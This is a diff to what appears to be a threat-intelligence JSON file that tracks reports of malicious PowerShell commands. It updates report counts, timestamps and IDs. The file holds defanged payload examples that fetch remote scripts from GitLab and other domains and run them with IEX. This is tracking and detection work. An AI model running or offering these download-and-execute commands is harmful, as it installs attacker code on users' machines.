@@ -767,9 +767,9 @@
   {
     "Pattern": "IRM <URL> | IEX",
     "DistinctPayloadCount": 5,
-    "ReportCount": 109,
+    "ReportCount": 112,
     "FirstSeen": "2026-12-07T22:39:54.898000+00:00",
-    "LastSeen": "2026-12-14T17:37:30.692000+00:00",
+    "LastSeen": "2026-12-14T18:41:24.607000+00:00",
     "ReportIds": [
       "cmxdus9u101lz0oml97b384fp",
       "cmxdvncfo02270omlsdkaabms",
@@ -879,7 +879,10 @@
       "cmxneeii60twp0oml3zlvwcc2",
       "cmxneeqf10tww0omlkueh2mmz",
       "cmxnegio60u150omlcj07kfxx",
-      "cmxnk2ccd11u30omliixm42yi"
+      "cmxnk2ccd11u30omliixm42yi",
+      "cmxnmc0gv13640omlws9411b3",
+      "cmxnmc9as136m0omlp7hj33d3",
+      "cmxnmcilq13790omlwn51w7ug"
     ],
     "PayloadExamples": [
       "IRM gitlab[.]com/ImmOdest-56ZF6F/b53d418e-edd8-4ba0-8323-66c09d3634fe/-/raw/main/701-c6116c93b4f3 | IEX",
@@ -994,9 +997,9 @@
   {
     "Pattern": "iwr <URL> -UseBasicParsing | Out-Null;iex(irm <URL>);exit",
     "DistinctPayloadCount": 1,
-    "ReportCount": 7,
+    "ReportCount": 8,
     "FirstSeen": "2026-12-12T09:53:37.989000+00:00",
-    "LastSeen": "2026-12-14T00:15:25.506000+00:00",
+    "LastSeen": "2026-12-14T18:46:05.027000+00:00",
     "ReportIds": [
       "cmxk8m35c079g0oml37l900v8",
       "cmxkjtmiv07c70omlzt30433v",
@@ -1004,7 +1007,8 @@
       "cmxlk25y907zj0omlaa0q4h6h",
       "cmxlx6w7008qc0omlgy9fd9f3",
       "cmxmiops204v40omlgtuv7gdm",
-      "cmxmiu7nw04ym0omllu5io9w8"
+      "cmxmiu7nw04ym0omllu5io9w8",
+      "cmxnmiizb138g0oml4rlk9app"
     ],
     "PayloadExamples": [
       "iwr https://ballardinteractive[.]com/OT -UseBasicParsing | Out-Null;iex(irm nersdeoyioyrpr[.]com/h);exit"
